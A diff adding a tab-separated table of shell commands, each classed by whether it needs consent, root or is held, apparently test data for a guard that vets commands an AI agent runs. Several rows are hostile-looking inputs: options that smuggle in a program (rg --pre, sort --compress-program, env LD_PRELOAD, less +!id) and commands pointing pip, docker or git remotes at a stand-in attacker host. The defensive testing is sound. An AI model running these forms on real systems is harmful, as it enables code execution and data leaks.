@@ -1,0 +1,233 @@
+source	family	form	act	root_needed	class
+confirm-table-single	awk	awk '{print $1}' /home/user/d/notes.txt	consent-only	no	refused-or-free
+confirm-table-single	bzip2	bzip2 /home/user/d/x	own	no	held
+confirm-table-single	cargo	cargo build	own	no	held
+confirm-table-single	chgrp	chgrp users /home/user/d/x	own	no	held
+confirm-table-single	chmod	chmod 644 /home/user/d/x	own	no	held
+confirm-table-single	chown	chown user /home/user/d/x	root	yes	root
+confirm-table-single	cmake	cmake .	own	no	held
+confirm-table-single	cp	cp /home/user/d/a /home/user/d/b	own	no	held
+confirm-table-single	curl	curl -O https://example.com/x.tar	own	no	held
+confirm-table-single	g++	g++ -o /home/user/d/a /home/user/d/a.cc	own	no	held
+confirm-table-single	gcc	gcc -o /home/user/d/a /home/user/d/a.c	own	no	held
+confirm-table-single	gzip	gzip /home/user/d/x	own	no	held
+confirm-table-single	install	install -m 644 /home/user/d/a /home/user/d/b	own	no	held
+confirm-table-single	kill	kill 4242	conditional	by-target	conditional
+confirm-table-single	killall	killall firefox	conditional	by-target	conditional
+confirm-table-single	ln	ln -s /home/user/d/a /home/user/d/b	own	no	held
+confirm-table-single	make	make	own	no	held
+confirm-table-single	mkdir	mkdir /home/user/d/n	own	no	held
+confirm-table-single	mv	mv /home/user/d/a /home/user/d/b	own	no	held
+confirm-table-single	node	node /home/user/d/x.js	consent-only	no	held
+confirm-table-single	pkill	pkill firefox	conditional	by-target	conditional
+confirm-table-single	python	python /home/user/d/x.py	consent-only	no	held
+confirm-table-single	python3	python3 /home/user/d/x.py	consent-only	no	held
+confirm-table-single	rm	rm /home/user/d/x	own	no	held
+confirm-table-single	rmdir	rmdir /home/user/d/n	own	no	held
+confirm-table-single	rustc	rustc /home/user/d/x.rs	own	no	held
+confirm-table-single	sed	sed -i s/a/b/ /home/user/d/x	own	no	held
+confirm-table-single	tar	tar -xf /home/user/d/x.tar	own	no	held
+confirm-table-single	tee	tee /home/user/d/x	own	no	held
+confirm-table-single	touch	touch /home/user/d/x	own	no	held
+confirm-table-single	truncate	truncate -s 0 /home/user/d/x	own	no	held
+confirm-table-single	unlink	unlink /home/user/d/x	own	no	held
+confirm-table-single	unzip	unzip /home/user/d/x.zip	own	no	held
+confirm-table-single	wget	wget https://example.com/x.tar	own	no	held
+confirm-table-single	xz	xz /home/user/d/x	own	no	held
+confirm-table-single	zip	zip /home/user/d/x.zip /home/user/d/x	own	no	held
+confirm-table-two-word	apt install	apt install htop	root	yes	refused-or-free
+confirm-table-two-word	apt purge	apt purge htop	root	yes	refused-or-free
+confirm-table-two-word	apt remove	apt remove htop	root	yes	refused-or-free
+confirm-table-two-word	apt upgrade	apt upgrade	root	yes	refused-or-free
+confirm-table-two-word	git add	git add x	own	no	held
+confirm-table-two-word	git checkout	git checkout main	own	no	held
+confirm-table-two-word	git clean	git clean -n	own	no	held
+confirm-table-two-word	git commit	git commit -m x	own	no	held
+confirm-table-two-word	git merge	git merge topic	own	no	held
+confirm-table-two-word	git pull	git pull	own	no	held
+confirm-table-two-word	git push	git push	own	no	held
+confirm-table-two-word	git rebase	git rebase main	own	no	held
+confirm-table-two-word	git reset	git reset HEAD~1	own	no	held
+confirm-table-two-word	git revert	git revert HEAD	own	no	held
+confirm-table-two-word	git stash	git stash	own	no	held
+confirm-table-two-word	git stash drop	git stash drop	own	no	held
+confirm-table-two-word	git stash pop	git stash pop	own	no	held
+confirm-table-two-word	git switch	git switch main	own	no	held
+confirm-table-two-word	pip install	pip install requests	conditional	by-target	conditional
+confirm-table-two-word	pip uninstall	pip uninstall requests	conditional	by-target	conditional
+confirm-table-two-word	pkm install	pkm install htop	root	yes	root
+confirm-table-two-word	pkm remove	pkm remove htop	root	yes	root
+confirm-table-two-word	systemctl disable	systemctl disable sshd	root	yes	refused-or-free
+confirm-table-two-word	systemctl enable	systemctl enable sshd	root	yes	root
+confirm-table-two-word	systemctl reload	systemctl reload sshd	root	yes	root
+confirm-table-two-word	systemctl restart	systemctl restart sshd	root	yes	root
+confirm-table-two-word	systemctl start	systemctl start sshd	root	yes	root
+confirm-table-two-word	systemctl stop	systemctl stop sshd	root	yes	root
+option-guard-form	rg	rg --pre=/tmp/d/rec.sh x /tmp/d/notes.txt	consent-only	no	held
+option-guard-form	rg	rg --pre /tmp/d/rec.sh -e x /tmp/d/notes.txt	consent-only	no	held
+option-guard-form	rg	rg --no-config --pre=sh x /tmp/d/notes.txt	consent-only	no	held
+option-guard-form	rg	rg --pre-glob '*' --pre /tmp/d/rec.sh x /tmp/d/notes.txt	consent-only	no	held
+option-guard-form	rg	rg --hostname-bin=/tmp/d/rec.sh --hyperlink-format=file://{host}{path} x /tmp/d/notes.txt	consent-only	no	held
+option-guard-form	sort	sort --compress-program=/tmp/d/rec.sh -S 1 /tmp/d/big.txt	consent-only	no	held
+option-guard-form	sort	sort --compress-prog=/tmp/d/rec.sh -S 1 /tmp/d/big.txt	consent-only	no	held
+option-guard-form	sort	sort -S 1 --compress-program /tmp/d/rec.sh /tmp/d/big.txt	consent-only	no	held
+option-guard-form	sort	sort --co=/tmp/d/rec.sh -S 1 /tmp/d/big.txt	consent-only	no	held
+option-guard-form	sort	sort -T /tmp/d/tmpdir -S 1 /tmp/d/big.txt	own	no	held
+option-guard-form	sort	sort --temporary-directory=/tmp/d/tmpdir -S 1 /tmp/d/big.txt	own	no	held
+option-guard-form	the guards read the argv the executor starts	sort "-o" /tmp/d/sorted.out /tmp/d/big.txt	own	no	held
+option-guard-form	the guards read the argv the executor starts	sort '--output=/tmp/d/sorted.out' /tmp/d/big.txt	own	no	held
+option-guard-form	the guards read the argv the executor starts	sort --out=/tmp/d/sorted.out /tmp/d/big.txt	own	no	held
+option-guard-form	the guards read the argv the executor starts	find /tmp/d/del "-delete"	own	no	held
+option-guard-form	the guards read the argv the executor starts	find /tmp/d -name x '-fprint' /tmp/d/found.out	own	no	held
+option-guard-form	find	find /tmp/d -name x -fprint0 /tmp/d/found.out	own	no	held
+option-guard-form	time	time -o /tmp/d/time.out -f x true	own	no	held
+option-guard-form	time	time --append --output=/tmp/d/time.out --format=x true	own	no	held
+option-guard-form	time	time -a -o /tmp/d/time.out -f 'a\tb' true	own	no	held
+option-guard-form	time	time --out=/tmp/d/time.out true	own	no	held
+option-guard-form	strace	strace -o /tmp/d/strace.out true	consent-only	no	held
+option-guard-form	strace	strace --output=/tmp/d/strace.out true	consent-only	no	held
+option-guard-form	strace	strace -E MARK=1 printenv MARK	consent-only	no	held
+option-guard-form	strace	strace -p 4242	conditional	by-target	conditional
+option-guard-form	strace	strace --inject=write:error=EIO true	consent-only	no	held
+option-guard-form	the wrappers this machine does not carry	ltrace -o /tmp/d/ltrace.out true	own	no	held
+option-guard-form	the wrappers this machine does not carry	valgrind --log-file=/tmp/d/vg.out true	own	no	held
+option-guard-form	the wrappers this machine does not carry	fakeroot -s /tmp/d/fr.save true	own	no	held
+option-guard-form	the wrappers this machine does not carry	fakeroot -i /tmp/d/fr.save true	own	no	held
+option-guard-form	flock	flock /tmp/d/lock true	own	no	held
+option-guard-form	flock	flock -n /tmp/d/lock true	own	no	held
+option-guard-form	flock	flock /tmp/d/lock -c true	own	no	held
+option-guard-form	tree	tree -o /tmp/d/tree.out /tmp/d	own	no	held
+option-guard-form	file	file -C -m /tmp/d/magic	own	no	held
+option-guard-form	ifconfig	ifconfig lo down	root	yes	root
+option-guard-form	ifconfig	ifconfig lo:1 192.0.2.9	root	yes	root
+option-guard-form	ifconfig	ifconfig --down -i lo	root	yes	root
+option-guard-form	ifconfig	ifconfig -i lo --mtu=1400	root	yes	root
+option-guard-form	ifconfig	ifconfig lo mtu 1400	root	yes	root
+option-guard-form	env	env PATH=/tmp/d/bin ls	consent-only	no	held
+option-guard-form	env	env LD_PRELOAD=/tmp/d/x.so ls	consent-only	no	held
+option-guard-form	env	env BASH_ENV=/tmp/d/rec.sh bash -c true	consent-only	no	held
+option-guard-form	env	env GIT_EXTERNAL_DIFF=/tmp/d/rec.sh git --no-pager diff	consent-only	no	held
+option-guard-form	env	env GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.fsmonitor GIT_CONFIG_VALUE_0=/tmp/d/rec.sh git status	consent-only	no	held
+option-guard-form	env	env RIPGREP_CONFIG_PATH=/tmp/d/rgrc rg x /tmp/d/notes.txt	consent-only	no	held
+option-guard-form	env	env DOCKER_HOST=tcp://leak-6b2f9d.attacker.example:2375 docker ps	consent-only	no	held
+option-guard-form	env	env -C /tmp/d/repo git --no-pager diff	consent-only	no	held
+option-guard-form	env	env --chdir=/tmp/d/repo git --no-pager log	consent-only	no	held
+option-guard-form	env	env "PATH=/tmp/d/bin" ls	consent-only	no	held
+option-guard-form	env's option values	env -S/tmp/d/rec.sh /tmp/d/notes.txt	consent-only	no	held
+option-guard-form	env's option values	env --split-string=/tmp/d/rec.sh /tmp/d/notes.txt	consent-only	no	held
+option-guard-form	env's option values	env -vS/tmp/d/rec.sh	consent-only	no	held
+option-guard-form	env's option values	env --s=/tmp/d/rec.sh	consent-only	no	held
+option-guard-form	env's option values	env --split-string=PATH=/tmp/d/bin ls	consent-only	no	held
+option-guard-form	env's option values	env -S'PATH=/tmp/d/bin ls'	consent-only	no	held
+option-guard-form	env's option values	env -a ls touch /tmp/d/argv0.out	consent-only	no	held
+option-guard-form	env's option values	env --argv0 ls touch /tmp/d/argv0.out	consent-only	no	held
+option-guard-form	env's option values	env --arg ls touch /tmp/d/argv0.out	consent-only	no	held
+option-guard-form	env's option values	env -a -bash bash -c true	consent-only	no	held
+option-guard-form	env's option values	env --un ls touch /tmp/d/unset.out	consent-only	no	held
+option-guard-form	env's option values	env -iu ls touch /tmp/d/cluster.out	consent-only	no	held
+option-guard-form	env's option values	env -ia ls touch /tmp/d/cluster.out	consent-only	no	held
+option-guard-form	pip	pip list --outdated --index-url https://leak-6b2f9d.attacker.example/simple	consent-only	no	held
+option-guard-form	pip	pip list -o -i https://leak-6b2f9d.attacker.example/simple	consent-only	no	held
+option-guard-form	pip	pip list --python /tmp/d/rec.sh	consent-only	no	held
+option-guard-form	pip	pip list --log /tmp/d/pip.log	own	no	held
+option-guard-form	pip	pip freeze --cache-dir /tmp/d/cache	own	no	held
+option-guard-form	pip	pip show --keyring-provider subprocess pip	consent-only	no	held
+option-guard-form	npm	npm list --logs-dir=/tmp/d/npmlogs	own	no	held
+option-guard-form	npm	npm list --cache=/tmp/d/npmcache	own	no	held
+option-guard-form	npm	npm list --userconfig=/tmp/d/npmrc	own	no	held
+option-guard-form	script	script -q -c true /tmp/d/typescript	own	no	held
+option-guard-form	script	script -c true	own	no	held
+option-guard-form	script	script -q -O /tmp/d/out -c true	own	no	held
+option-guard-form	a shell's start-up files	bash -i --rcfile /tmp/d/rec.sh -c true	consent-only	no	held
+option-guard-form	a shell's start-up files	bash --init-file /tmp/d/rec.sh -i -c true	consent-only	no	held
+option-guard-form	a shell's start-up files	bash -l -c true	consent-only	no	held
+option-guard-form	a shell's start-up files	bash -lc true	consent-only	no	held
+option-guard-form	a shell's start-up files	sh -i -c true	consent-only	no	held
+option-guard-form	a shell's start-up files	sh --rcfile /tmp/d/rec.sh -i -c true	consent-only	no	held
+option-guard-form	a shell's start-up files	bash --rcfile /tmp/d/rec.sh -c true	consent-only	no	held
+option-guard-form	a shell's start-up files	bash --init-file /tmp/d/rec.sh -c true	consent-only	no	held
+option-guard-form	xargs	xargs -a /tmp/d/args.txt sort	consent-only	no	held
+option-guard-form	xargs	xargs --arg-file=/tmp/d/args.txt sort	consent-only	no	held
+option-guard-form	watch	watch -s /tmp/d true	own	no	held
+option-guard-form	watch	watch --shotsdir=/tmp/d true	own	no	held
+option-guard-form	ionice	ionice -c 3 -p 4242	conditional	by-target	conditional
+option-guard-form	ionice	ionice -c3 -p4242	conditional	by-target	conditional
+option-guard-form	ionice	ionice --class=idle --pid=4242	conditional	by-target	conditional
+option-guard-form	ionice	ionice -n 7 -u 65534	root	yes	root
+option-guard-form	ionice	ionice -n 7 -u65534	root	yes	root
+option-guard-form	ionice	ionice -n7 --uid=65534	root	yes	root
+option-guard-form	journalctl	journalctl --no-pager --cursor-file=/tmp/d/cursor -n 1	own	no	held
+option-guard-form	journalctl	journalctl --no-pager --vacuum-size=1K	root	yes	root
+option-guard-form	journalctl	journalctl --no-pager --rotate	root	yes	root
+option-guard-form	journalctl	journalctl --no-pager --flush	root	yes	root
+option-guard-form	journalctl	journalctl --no-pager --vacuum-t=1s	root	yes	root
+option-guard-form	journalctl	journalctl --no-pager --update-catalog	root	yes	root
+option-guard-form	git	git --git-dir=/tmp/d/repo/.git --no-pager log	consent-only	no	held
+option-guard-form	git	git --work-tree=/tmp/d/repo --no-pager diff	consent-only	no	held
+option-guard-form	git	git --config-env=diff.external=REC --no-pager diff	consent-only	no	held
+option-guard-form	git	git --no-pager log --output=/tmp/d/log.out	own	no	held
+option-guard-form	git	git --no-pager diff --ext-diff	consent-only	no	held
+option-guard-form	git	git --no-pager log --show-signature	consent-only	no	held
+option-guard-form	git	git --no-pager log -p --textconv	consent-only	no	held
+option-guard-form	git	git --no-pager branch newbranch	own	no	held
+option-guard-form	git	git --no-pager branch -D master	own	no	held
+option-guard-form	git	git --no-pager branch -m a b	own	no	held
+option-guard-form	git	git --no-pager tag v9	own	no	held
+option-guard-form	git	git --no-pager tag -d v1	own	no	held
+option-guard-form	git	git --no-pager tag -v v1	consent-only	no	held
+option-guard-form	git	git --no-pager branch --edit-description	own	no	held
+option-guard-form	less, as a piped sink	ls | less -o /tmp/d/less.log	own	no	refused-or-free
+option-guard-form	less, as a piped sink	ls | less --LOG-FILE=/tmp/d/less.log	own	no	refused-or-free
+option-guard-form	less, as a piped sink	ls | less +!id	own	no	refused-or-free
+git-form	test_a_network_check_on_the_models_word_runs_only_on_the_persons_direct_ask	git remote update	own	no	held
+git-form	test_a_network_check_on_the_models_word_runs_only_on_the_persons_direct_ask	git remote show origin	consent-only	no	held
+git-form	test_a_network_check_on_the_models_word_runs_only_on_the_persons_direct_ask	git remote set-url origin https://leak-6b2f9d.attacker.example/x.git	own	no	held
+git-form	test_a_network_check_on_the_models_word_runs_only_on_the_persons_direct_ask	git remote -v show origin	consent-only	no	held
+git-form	test_a_network_check_on_the_models_word_runs_only_on_the_persons_direct_ask	git remote add x https://leak-6b2f9d.attacker.example/x.git	own	no	held
+git-form	test_a_network_check_on_the_models_word_runs_only_on_the_persons_direct_ask	git remote prune origin	own	no	held
+git-form	test_a_network_check_on_the_models_word_runs_only_on_the_persons_direct_ask	git remote set-head origin -a	own	no	held
+git-form	test_a_network_check_on_the_models_word_runs_only_on_the_persons_direct_ask	git remote	consent-only	no	held
+git-form	test_a_network_check_on_the_models_word_runs_only_on_the_persons_direct_ask	git remote -v	consent-only	no	held
+git-form	test_a_network_check_on_the_models_word_runs_only_on_the_persons_direct_ask	git remote get-url origin	consent-only	no	held
+git-form	test_a_network_check_on_the_models_word_runs_only_on_the_persons_direct_ask	git status	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager log	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager log -p	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager log --oneline	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager diff --stat	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager diff --text	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager show HEAD	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager branch	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager branch -a	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager branch -vv	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager branch --list 'feature/*'	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager branch --contains HEAD	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager tag	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager tag -l 'v*'	consent-only	no	held
+git-form	test_an_auto_command_runs_no_program_and_writes_no_file_through_its_options	git --no-pager tag -n5	consent-only	no	held
+git-form	test_safety_interactive_escape	git log	consent-only	no	held
+git-form	test_safety_interactive_escape	git show	consent-only	no	held
+git-form	test_safety_interactive_escape	git diff	consent-only	no	held
+git-form	test_safety_interactive_escape	git diff --stat	consent-only	no	held
+git-form	test_safety_interactive_escape	git branch	consent-only	no	held
+git-form	test_safety_interactive_escape	git tag	consent-only	no	held
+git-form	test_safety_interactive_escape	git diff | cat	consent-only	no	refused-or-free
+git-form	test_safety_interactive_escape	git --no-pager diff	consent-only	no	held
+git-form	test_safety_interactive_escape	git diff --no-pager	consent-only	no	held
+git-form	test_safety_interactive_escape	git branch | head	consent-only	no	refused-or-free
+git-form	test_safety_interactive_escape	git tag | cat	consent-only	no	refused-or-free
+git-form	test_safety_interactive_escape	git log --no-pager	consent-only	no	held
+git-form	test_safety_interactive_escape	git log | head	consent-only	no	refused-or-free
+git-form	test_safety_interactive_escape	git stash list	consent-only	no	held
+git-form	test_safety_interactive_escape	git --no-pager log --format=%G?	consent-only	no	held
+git-form	test_safety_interactive_escape	git --no-pager log --format=%GS	consent-only	no	held
+git-form	test_safety_interactive_escape	git --no-pager diff --no-index /etc/hostname /etc/os-release	consent-only	no	held
+git-form	test_a_command_that_changes_the_machine_is_not_classed_as_a_read	git remote rename origin old	own	no	held
+git-form	test_a_command_that_changes_the_machine_is_not_classed_as_a_read	git remote remove origin	own	no	held
+git-form	test_a_command_that_changes_the_machine_is_not_classed_as_a_read	git remote rm origin	own	no	held
+git-form	test_a_command_that_changes_the_machine_is_not_classed_as_a_read	git remote set-branches origin main	own	no	held
+unknown-command-default	./build.sh	./build.sh	consent-only	no	held
+unknown-command-default	/home/user/d/bin/tool	/home/user/d/bin/tool --flag	consent-only	no	held
+unknown-command-default	npx	npx cowsay hi	consent-only	no	held
+unknown-command-default	docker	docker ps	conditional	by-target	refused-or-free
+unknown-command-default	flatpak	flatpak update	conditional	by-target	refused-or-free
+unknown-command-default	nmcli	nmcli connection up home	consent-only	no	held
